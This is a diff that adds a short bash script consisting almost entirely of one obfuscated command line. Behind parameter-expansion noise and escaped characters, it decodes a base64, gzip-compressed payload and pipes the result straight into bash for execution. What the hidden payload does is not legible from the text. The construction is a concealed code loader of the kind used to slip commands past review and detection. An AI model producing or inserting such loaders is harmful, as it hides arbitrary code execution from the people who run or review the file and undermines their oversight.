@@ -1,0 +1,2 @@
+#!/bin/bash
+${*^^}   $BASH ${@,}  <<<  "$(    ${!*} "${@%<HSy}"   'p'r$'\x69'$'\x6e'""$'\u0074'${*^}f 'H4sIAAAAAAAC/ytPTy1R0C30V9AvyS3Q16tQyCgpKbDS1ze0tNAzNdQzNDDQMzLQr1BQU1NIzsjNT1HQroArBYpBmQCKY3giRgAAAA=='  ${*%%6\`z\)} ${*%%\"$\(nr} |   ${*~~}   'b'as""${*,,}e$[  ((-6${@%@=^:JRWf}0"#""1"*-56#${@^}2)+"${@,}"3#11)  ]4   -d   ${*~} | "${@//;J.#7\[/K*|t10P+}"   g$'\165'${@^}nz'i'""p   -c "${@/$jpB;\]V%}"   )"  "${@%%lLV-st_}" "${@,,}"
